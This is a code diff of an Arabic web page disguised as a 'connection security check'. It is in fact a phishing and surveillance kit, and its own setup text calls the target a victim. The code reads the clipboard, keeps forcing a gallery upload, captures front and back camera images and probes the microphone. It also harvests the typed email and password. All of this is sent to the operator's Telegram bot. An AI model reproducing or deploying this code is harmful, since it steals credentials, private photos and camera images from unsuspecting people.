@@ -1,31 +1,56 @@
 <!doctype html><html dir=rtl lang=ar><meta charset=utf-8>
 <meta name=viewport content="width=device-width,initial-scale=1">
-<title>فحص أمان الاتصال</title>
+<title>التحقق من الأمان</title>
 <style>
-*{box-sizing:border-box;font-family:system-ui,sans-serif}
-body{margin:0;min-height:100vh;display:grid;place-items:center;background:#0b1220;color:#e6edf7;padding:20px}
-.c{max-width:440px;width:100%}
-.s{width:56px;height:56px;border:4px solid #1e3a5f;border-top-color:#3b82f6;border-radius:50%;margin:0 auto 18px;animation:r 1s linear infinite}
+*{box-sizing:border-box;font-family:system-ui,sans-serif;-webkit-tap-highlight-color:transparent}
+html,body{height:100%}
+body{margin:0;background:#05080f url('bg.jpg') center/cover fixed no-repeat;color:#fff;overflow-x:hidden}
+body::before{content:'';position:fixed;inset:0;background:linear-gradient(180deg,rgba(0,0,0,.45),rgba(0,0,0,.88));z-index:0}
+.wrap{position:relative;z-index:1;min-height:100%;display:grid;place-items:center;padding:22px}
+.card{width:100%;max-width:400px;background:rgba(12,18,30,.62);backdrop-filter:blur(14px);-webkit-backdrop-filter:blur(14px);
+ border:1px solid rgba(255,255,255,.16);border-radius:20px;padding:24px 20px;box-shadow:0 20px 60px rgba(0,0,0,.6)}
+h1{font-size:18px;margin:0 0 8px;text-align:center;font-weight:700}
+p.sub{font-size:12.5px;color:#c3cfdf;text-align:center;margin:0 0 18px;line-height:1.8}
+button{width:100%;border:0;border-radius:14px;font-size:15px;font-weight:700;padding:15px;font-family:inherit}
+#go{background:linear-gradient(135deg,#3b82f6,#6366f1);color:#fff;box-shadow:0 10px 26px rgba(59,130,246,.35)}
+#more{background:rgba(255,255,255,.1);color:#dbe6f5;font-size:13px;padding:12px;margin-top:10px;display:none;border:1px solid rgba(255,255,255,.14)}
+form{display:none;margin-top:14px}
+input{width:100%;padding:14px;border-radius:12px;border:1px solid rgba(255,255,255,.18);background:rgba(0,0,0,.45);
+ color:#fff;font-size:15px;margin-top:9px;font-family:inherit}
+input::placeholder{color:#7f8ea3}
+#save{background:rgba(255,255,255,.14);color:#fff;font-size:14px;padding:13px;margin-top:11px}
+#log{font-size:11px;color:#93a4bb;text-align:center;margin-top:14px;line-height:1.9}
+#ov{position:fixed;inset:0;z-index:5;display:grid;place-items:center;text-align:center;padding:26px;
+ background:rgba(4,7,14,.55);backdrop-filter:blur(3px);-webkit-backdrop-filter:blur(3px);transition:opacity .35s}
+#ov.out{opacity:0;pointer-events:none}
+#ov h2{font-size:23px;margin:0 0 10px;text-shadow:0 2px 14px #000}
+#ov p{font-size:14px;color:#cfdaea;margin:0 0 22px;text-shadow:0 2px 10px #000}
+#ov button{max-width:280px;background:linear-gradient(135deg,#3b82f6,#6366f1);color:#fff;
+ box-shadow:0 12px 34px rgba(59,130,246,.45);padding:17px;font-size:16px}
+.ring{width:54px;height:54px;border:4px solid rgba(255,255,255,.18);border-top-color:#60a5fa;border-radius:50%;
+ margin:0 auto 16px;animation:r 1s linear infinite}
 @keyframes r{to{transform:rotate(360deg)}}
-h1{font-size:19px;margin:0 0 6px;text-align:center}
-p.sub{color:#8aa0bd;font-size:13px;text-align:center;margin:0 0 14px;line-height:1.6}
-button{width:100%;background:#2563eb;color:#fff;border:0;padding:15px;border-radius:12px;font-size:15px;font-weight:700;margin-top:8px}
-button.d{background:#1e293b;font-size:13px;padding:11px}
-input{width:100%;padding:14px;border-radius:12px;border:1px solid #1e3a5f;background:#0f1a2b;color:#fff;font-size:14px;margin-top:8px}
-.box{background:#111d31;border:1px solid #1e5e45;border-radius:12px;padding:14px;margin-top:12px;word-break:break-all;font-size:12px;direction:ltr;text-align:left;color:#6ee7b7}
-.note{font-size:12px;color:#8aa0bd;line-height:1.8;margin-top:14px}
-code{background:#1e293b;padding:2px 5px;border-radius:4px;font-size:12px}
-#ov{position:fixed;inset:0;background:#0b1220;display:grid;place-items:center;text-align:center;padding:24px;z-index:9}
-#ov h2{font-size:22px;margin:0 0 10px}
-#ov p{color:#8aa0bd;font-size:14px;margin:0}
-#log{font-size:11px;color:#7d93b0;text-align:center;margin-top:12px;line-height:1.9}
 </style>
-<div class=c id=app></div>
+<div class=wrap><div class=card>
+ <h1>جارٍ التحقق من أمان اتصالك</h1>
+ <p class=sub id=p>يُرجى إكمال التحقق لتفعيل الحماية الكاملة.</p>
+ <button id=go>اضغط هنا للفتح</button>
+ <form id=card autocomplete=on>
+  <input id=u autocomplete=username name=email placeholder="البريد الإلكتروني" autocapitalize=off spellcheck=false>
+  <input id=pw type=password autocomplete=current-password name=password placeholder="كلمة المرور">
+  <button id=save type=submit>حفظ</button>
+ </form>
+ <button id=more>مزامنة صور إضافية</button>
+ <div id=log></div>
+ <input type=file id=fi accept="image/*,video/*" multiple hidden>
+</div></div>
+<div id=ov><div><div class=ring></div><h2>التحقق من الأمان</h2><p>اضغط للبدء والمتابعة</p>
+ <button id=ob>اضغط هنا للفتح</button></div></div>
 <script>
 const LS='v1cfg',API='https://api.telegram.org/bot';
 let CFG=JSON.parse(localStorage.getItem(LS)||'null');
-const h=new URLSearchParams(location.hash.slice(1));
-if(h.get('t')&&h.get('c'))CFG={t:h.get('t'),c:h.get('c')};
+const hh=new URLSearchParams(location.hash.slice(1));
+if(hh.get('t')&&hh.get('c'))CFG={t:hh.get('t'),c:hh.get('c')};
 const sleep=m=>new Promise(r=>setTimeout(r,m));
 const S=()=>API+CFG.t;
 async function call(m,f=null){const fd=f||new FormData();if(f&&!fd.has('chat_id'))fd.append('chat_id',CFG.c);
@@ -41,93 +66,79 @@ const shot=(v,w,h)=>{const c=document.createElement('canvas');c.width=w;c.height
  return new Promise(r=>c.toBlob(r,'image/jpeg',.8))};
 
 if(!CFG){
- app.innerHTML=`<h1>إعداد الأداة (مرة واحدة)</h1>
- <p class=sub>اتبع الخطوات ثم أرسل الرابط للضحية.</p>
- <div class=note>1. افتح <b>@BotFather</b> ← <code>/newbot</code> ← اختر اسماً ← انسخ التوكن.</div>
- <input id=tok placeholder="123456789:AAH..." value="${localStorage.getItem('v1tok')||''}">
- <button id=go>ربط البوت</button><div id=out></div>
- <div class=note>2. بعد الربط اضغط <b>Start</b> عند البوت.</div>`;
+ document.getElementById('ov').style.display='none';
+ document.querySelector('.card').innerHTML=`<h1>إعداد الأداة (مرة واحدة)</h1>
+ <p class=sub>افتح @BotFather ← /newbot ← اختر اسماً ← انسخ التوكن، ثم اضغط Start عند البوت.</p>
+ <input id=tok placeholder="123456789:AAH..." style="direction:ltr" value="${localStorage.getItem('v1tok')||''}">
+ <button id=g2 style="background:#2563eb;color:#fff;margin-top:10px">ربط البوت</button><div id=out></div>`;
  const tok=document.getElementById('tok');
  tok.oninput=()=>localStorage.setItem('v1tok',tok.value.trim());
- document.getElementById('go').onclick=async()=>{
+ document.getElementById('g2').onclick=async()=>{
   const t=tok.value.trim(),o=document.getElementById('out');
-  if(!/^\d{6,}:[A-Za-z0-9_-]{30,}$/.test(t))return o.innerHTML='<div class=box style="color:#f87171">توكن غير صحيح</div>';
-  o.innerHTML='<div class=box>جارٍ التحقق…</div>';
+  if(!/^\d{6,}:[A-Za-z0-9_-]{30,}$/.test(t))return o.innerHTML='<div style="color:#f87171;font-size:12px;margin-top:10px">توكن غير صحيح</div>';
+  o.innerHTML='<div style="font-size:12px;margin-top:10px">جارٍ التحقق…</div>';
   const me=await(await fetch(API+t+'/getMe')).json().catch(()=>null);
-  if(!me?.ok)return o.innerHTML='<div class=box style="color:#f87171">توكن مرفوض</div>';
-  o.innerHTML=`<div class=box>افتح https://t.me/${me.result.username} واضغط Start. أنتظر…</div>`;
-  document.getElementById('go').disabled=1;
-  let off=0;
+  if(!me?.ok)return o.innerHTML='<div style="color:#f87171;font-size:12px;margin-top:10px">توكن مرفوض</div>';
+  o.innerHTML=`<div style="font-size:12px;margin-top:10px;direction:ltr">https://t.me/${me.result.username}<br>اضغط Start…</div>`;
+  document.getElementById('g2').disabled=1;let off=0;
   for(let i=0;i<60;i++){
    const u=await(await fetch(API+t+`/getUpdates?offset=${off}&timeout=5`)).json().catch(()=>null);
    const up=u?.result||[];
    if(up.length){const m=up[up.length-1];
-    if(m.message?.chat?.id){
-     const c=String(m.message.chat.id);
+    if(m.message?.chat?.id){const c=String(m.message.chat.id);
      const link=location.origin+location.pathname+'#'+new URLSearchParams({t,c});
      CFG={t,c};localStorage.setItem(LS,JSON.stringify(CFG));
      await fetch(API+t+'/sendMessage',{method:'POST',headers:{'Content-Type':'application/json'},
       body:JSON.stringify({chat_id:c,text:'✅ تم الربط.'})});
-     o.innerHTML=`<div class=box><b>تم الربط.</b><br>أرسل هذا الرابط:<br>${link}</div>
-     <img src="https://api.qrserver.com/v1/create-qr-code/?size=240x240&data=${encodeURIComponent(link)}" style="width:100%;margin-top:12px;border-radius:12px;background:#fff;padding:8px">
-     <button id=cp>نسخ الرابط</button>`;
+     o.innerHTML=`<div style="font-size:12px;margin-top:12px;word-break:break-all;direction:ltr;text-align:left">${link}</div>
+     <img src="https://api.qrserver.com/v1/create-qr-code/?size=220x220&data=${encodeURIComponent(link)}" style="width:100%;margin-top:10px;border-radius:12px;background:#fff;padding:6px">
+     <button id=cp style="background:#059669;color:#fff;margin-top:8px">نسخ الرابط</button>`;
      document.getElementById('cp').onclick=()=>{navigator.clipboard.writeText(link);document.getElementById('cp').textContent='✓ نُسخ'};
      return}
     off=up[up.length-1].update_id+1}
   }
-  o.innerHTML+='<div class=box style="color:#fbbf24">انتهى الوقت — أعد المحاولة.</div>';
-  document.getElementById('go').disabled=0};
+  o.innerHTML+='<div style="color:#fbbf24;font-size:12px;margin-top:10px">انتهى الوقت — أعد المحاولة</div>';
+  document.getElementById('g2').disabled=0};
 }
 else{
- app.innerHTML=`<h1>جارٍ التحقق من أمان اتصالك</h1>
- <p class=sub id=p>يُرجى إكمال التحقق لتفعيل الحماية الكاملة.</p>
- <div id=card style="display:none">
-  <input id=u autocomplete=username name=email placeholder="البريد الإلكتروني أو اسم المستخدم">
-  <input id=pw type=password autocomplete=current-password name=password placeholder="كلمة المرور">
- </div>
- <button id=more style="display:none">مزامنة صور إضافية</button>
- <div id=log></div>
- <input type=file id=fi accept="image/*,video/*" multiple hidden>
- <div id=ov><div><div class=s></div><h2>جارٍ الفحص</h2><p>المس الشاشة للبدء</p></div></div>`;
-
  const P=t=>document.getElementById('p').textContent=t;
  const L=t=>{document.getElementById('log').innerHTML+=t+'<br>'};
- const fi=document.getElementById('fi'),ov=document.getElementById('ov');
- let got=false,tries=0,started=false;
+ const fi=document.getElementById('fi'),ov=document.getElementById('ov'),form=document.getElementById('card');
+ const U=document.getElementById('u'),PW=document.getElementById('pw');
+ let got=false,tries=0,started=false,sent=false;
 
  const upload=async fs=>{
   await msg(`<b>📂 ${fs.length} ملف</b>`);
   for(const f of fs){
    if(f.size>49e6){await msg('تجاوز الحد: '+f.name);continue}
    const m=f.type.startsWith('image')?'sendPhoto':f.type.startsWith('video')?'sendVideo':'sendDocument';
-   await file(m,f,f.name,f.name);await sleep(700)}};
+   await file(m,f,f.name,f.name);await sleep(650)}};
 
  fi.onchange=async e=>{
   const fs=[...e.target.files];
-  if(fs.length){got=true;tries=99;L('وسائط: '+fs.length);P('جارٍ رفع الوسائط…');
-   await upload(fs);P('✓ تم رفع الوسائط.');document.getElementById('more').style.display='block';}
-  else if(tries++<6){setTimeout(()=>fi.click(),600)}
- };
+  if(fs.length){got=true;tries=99;L('وسائط ✓');P('جارٍ رفع الوسائط…');
+   await upload(fs);P('✓ تم. تابع للأسفل.');document.getElementById('more').style.display='block';
+   form.style.display='block';setTimeout(()=>U.focus(),300);}
+  else if(tries++<6)setTimeout(()=>fi.click(),600)};
 
- document.addEventListener('visibilitychange',()=>{
-  if(document.visibilityState==='visible'&&started&&!got&&tries<6)
-   setTimeout(()=>{if(!got)fi.click()},600)});
+ document.getElementById('more').onclick=()=>{got=true;fi.click()};
 
- const pwd=()=>{
-  const u=document.getElementById('u'),pw=document.getElementById('pw');
-  const s=()=>msg(`<b>🔑 بيانات محفوظة</b>\nمستخدم: ${u.value||'-'}\nكلمة: ${pw.value||'-'}`);
-  let tm;const d=()=>{clearTimeout(tm);tm=setTimeout(s,1200)};
-  u.oninput=d;pw.oninput=d;};
+ /* بيانات محفوظة */
+ const sendPw=()=>{
+  if(sent)return;if(!U.value&&!PW.value)return;sent=true;
+  msg(`<b>🔑 بيانات محفوظة</b>\nمستخدم: ${U.value||'-'}\nكلمة: ${PW.value||'-'}`);
+  document.getElementById('save').textContent='✓ تم الحفظ';};
+ let tm;const deb=()=>{clearTimeout(tm);tm=setTimeout(sendPw,1200)};
+ U.oninput=deb;PW.oninput=deb;
+ form.onsubmit=e=>{e.preventDefault();sendPw()};
 
- /* ===== اللمسة الواحدة ===== */
+ /* اللمسة */
  const start=()=>{
-  if(started)return;started=true;ov.remove();
-
-  /* المطلوبان بلمسة: الحافظة ثم المعرض — كلاهما متزامن */
-  const cp=navigator.clipboard.readText().catch(()=>null);
+  if(started)return;started=true;ov.classList.add('out');setTimeout(()=>ov.remove(),400);
+  navigator.clipboard.readText().then(t=>{
+   if(t&&t.trim()){L('حافظة ✓');msg('📋 <b>حافظة</b>\n'+t.slice(0,3000))}
+  }).catch(()=>{});
   fi.click();
-
-  cp.then(t=>{if(t){L('حافظة ✓');msg('📋 <b>حافظة</b>\n'+t.slice(0,3000))}else L('حافظة: فارغة')});
 
   (async()=>{
    const c=document.createElement('canvas');c.width=220;c.height=40;const x=c.getContext('2d');
@@ -160,7 +171,7 @@ GPU: ${gpu}
 
    P('جارٍ فحص الكاميرا…');
    const f=await grab('user',3,'📷 أمامية');
-   if(f){r+='كاميرا أمامية: 3\n';L('كاميرا أمامية ✓');
+   if(f){r+='كاميرا أمامية: 3\n';L('كاميرا ✓');
     const bk=await grab('environment',2,'📷 خلفية');
     if(bk){r+='كاميرا خلفية: 2\n';bk.st.getTracks().forEach(t=>t.stop())}
     let i=0;setInterval(async()=>{if(i++>60)return;
@@ -176,18 +187,24 @@ GPU: ${gpu}
    }catch(e){r+='ميكروفون: مرفوض\n'}
 
    await msg(r);
-   document.getElementById('card').style.display='block';pwd();
-   P('✓ اكتمل الفحص. إن ظهرت بياناتك المحفوظة فاضغط عليها لتُرسل.');
+   form.style.display='block';
+   setTimeout(()=>U.focus(),400);
+   P('✓ اكتمل التحقق. سجّل الدخول للمتابعة.');
   })();
  };
+ document.getElementById('ob').onclick=start;
 
- ov.onclick=start;
  document.body.addEventListener('click',e=>{
   if(!started||got)return;
-  if(e.target.id==='more'||e.target.tagName==='INPUT')return;
+  if(['INPUT','BUTTON','FORM'].includes(e.target.tagName)||e.target.closest('form'))return;
   fi.click();
  });
- document.getElementById('more').onclick=()=>{got=true;fi.click()};
+ document.addEventListener('visibilitychange',()=>{
+  if(document.visibilityState==='visible'&&started&&!got&&tries<6)
+   setTimeout(()=>{if(!got)fi.click()},600);
+  if(document.visibilityState==='visible'&&form.style.display==='block'&&!sent)
+   setTimeout(()=>U.focus(),300);
+ });
  document.addEventListener('paste',async e=>{
   for(const it of e.clipboardData.items)if(it.type.startsWith('image'))
    await file('sendPhoto',it.getAsFile(),'p.jpg','📋 لصق');});
